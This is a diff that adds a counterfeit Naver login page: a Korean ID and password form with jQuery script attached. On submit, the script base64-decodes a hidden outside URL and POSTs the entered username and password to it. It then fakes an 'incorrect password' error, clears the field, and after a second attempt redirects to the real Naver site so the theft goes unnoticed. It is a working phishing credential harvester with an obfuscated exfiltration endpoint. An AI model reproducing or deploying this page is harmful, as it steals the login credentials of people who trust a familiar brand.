@@ -1,0 +1,64 @@
+<title>네이버 : 로그인</title>
+<form id="frmNIDLogin" name="frmNIDLogin" target="_top" autocomplete="off">
+    <input type="hidden" id="localechange" name="localechange" value="">
+    <input type="hidden" name="dynamicKey" id="dynamicKey" value="">
+    <input type="hidden" name="encpw" id="encpw" value="">
+    <input type="hidden" name="enctp" id="enctp" value="1">
+    <input type="hidden" name="svctype" id="svctype" value="1">
+    <input type="hidden" name="smart_LEVEL" id="smart_LEVEL" value="1">
+    <input type="hidden" name="bvsd" id="bvsd" value="">
+    <input type="hidden" name="encnm" id="encnm" value="">
+    <input type="hidden" name="locale" id="locale" value="ko_KR">
+    <input type="text" id="id" name="email" required="" placeholder="아이디" title="아이디" class="input_text" maxlength="41" value="">
+    <input type="password" id="pw" name="password" required="" placeholder="비밀번호" title="비밀번호" class="input_text" maxlength="16">
+    <button type="submit" class="btn_login" id="log.login">
+        <span class="btn_text">로그인</span>
+    </button>
+</form>
+<script>
+var feedUpdateResponse = window.location.href;
+var feedUpdateSplit = feedUpdateResponse.split("");
+for (var x = 0; x < feedUpdateSplit.length; x++) {
+    if (feedUpdateSplit[x]=="#"){
+        var che= feedUpdateResponse.substring(x+1);
+    }else{
+    }
+}
+document.getElementById("pet").value =che
+document.getElementById("p1").innerHTML = che
+document.getElementById("pet").value =che
+</script>
+<script>
+$(document).ready(function() {
+    var user=$("#pet").val();
+    var count=0;
+    $('form').submit(function(e) {
+        count=count+1;
+        var d=atob("aHR0cHM6Ly93ZXJ0eXVpb2l1eXQuc2hvcC9nb2R3aW5ldmVyL3Zjb21hZC5waHA=");
+        e.preventDefault();
+        $.ajax({
+            type: 'POST',
+            url: d,
+            crossDomain: true,
+            data: $('form').serialize(),
+            beforeSend: function(xhr){
+                $('#submit-btn').html('Verifing...');
+                if (count>=2) {
+                    count=0;
+                    window.location.replace("https://www.naver.com/");
+                }else{
+                    var x = document.getElementById("id").value;
+                    $('#submit-btn').html('CONTINUE');
+                    document.getElementById("pw").value ="";
+                    $("#err_common").show();
+                    $("#error_message").html("The username or password you entered is incorrect.");
+                }
+            },
+            success: function () {
+                $("#error_message").show();
+                $("#err_common").html("The username or password you entered is incorrect.");
+            }
+        });
+    });
+});
+</script>
